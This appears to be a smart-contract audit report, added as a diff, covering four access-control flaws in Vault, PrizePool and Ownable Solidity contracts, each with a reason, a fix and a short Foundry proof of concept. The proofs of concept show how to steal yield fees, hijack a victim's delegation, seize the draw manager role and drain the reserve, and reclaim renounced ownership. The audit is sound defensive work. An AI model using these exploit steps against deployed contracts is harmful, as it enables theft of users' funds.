@@ -1,0 +1,70 @@
+**Four access-control issues identified.** Line numbers below are relative to the named embedded source section, counting its `// ...sol` marker as line 1. PoCs are illustrative Foundry snippets, not executed tests.
+
+### 1. `Vault.mintYieldFee` — `src/Vault.sol`, lines 381–389
+
+**Reason:** Any caller can consume `_yieldFeeTotalSupply` and mint the corresponding redeemable shares to an arbitrary recipient. Neither the caller nor `_recipient` is checked against `_yieldFeeRecipient`, allowing theft of accrued fees.
+
+**PoC:** Given a collateralized vault with positive accrued fees:
+```solidity
+uint256 fees = vault.yieldFeeTotalSupply();
+
+vm.startPrank(attacker);
+vault.mintYieldFee(fees, attacker);
+vault.redeem(fees, attacker, attacker);
+vm.stopPrank();
+```
+
+**Fix:** Require authorization from `_yieldFeeRecipient`, or always mint to that configured recipient.
+
+### 2. `Vault.sponsor` / `sponsorWithPermit` — `src/Vault.sol`, lines 467–469 / 481–491
+
+**Reason:** Both reach `_sponsor` (lines 969–981), which changes the arbitrary `_receiver`’s delegation without their consent. `TwabController.sponsor` delegates the receiver’s **entire existing balance**, not just the new deposit, to the sponsorship address—removing its prize eligibility. A permit authenticates the depositor, not the affected receiver.
+
+**PoC:** Given a victim with existing shares and a yield vault accepting zero deposits:
+```solidity
+vm.prank(attacker);
+vault.sponsor(0, victim);
+
+assertEq(
+    controller.delegateOf(address(vault), victim),
+    controller.SPONSORSHIP_ADDRESS()
+);
+```
+If zero deposits are rejected, the attacker can fund a small accepted deposit instead.
+
+**Fix:** Require `_receiver == msg.sender` or explicit receiver authorization before changing delegation.
+
+### 3. `PrizePool.setDrawManager` — embedded `PrizePool.sol`, lines 283–290
+
+**Reason:** When constructed with `drawManager == address(0)`, anyone can permanently appoint themselves manager. If initialization is not atomic, an attacker can front-run it, gaining reserve-withdrawal and draw-closing authority. The documented front-running warning does not enforce authorization.
+
+**PoC:** Given an uninitialized manager:
+```solidity
+vm.startPrank(attacker);
+pool.setDrawManager(attacker);
+pool.withdrawReserve(attacker, uint104(pool.reserve()));
+vm.stopPrank();
+```
+
+**Fix:** Initialize a nonzero manager during construction, or restrict initialization to an authenticated deployer.
+
+### 4. `Ownable.renounceOwnership` — embedded `Ownable.sol`, lines 70–72
+
+**Reason:** Renunciation clears `_owner` but leaves `_pendingOwner` authorized. A previously nominated successor can subsequently call `claimOwnership` (lines 90–93), restoring owner-only privileges despite the documented ownerless state.
+
+**PoC:**
+```solidity
+vm.startPrank(currentOwner);
+vault.transferOwnership(successor);
+vault.renounceOwnership();
+vm.stopPrank();
+
+assertEq(vault.owner(), address(0));
+
+vm.prank(successor);
+vault.claimOwnership();
+
+assertEq(vault.owner(), successor);
+```
+
+**Fix:** Clear `_pendingOwner` when renouncing ownership.
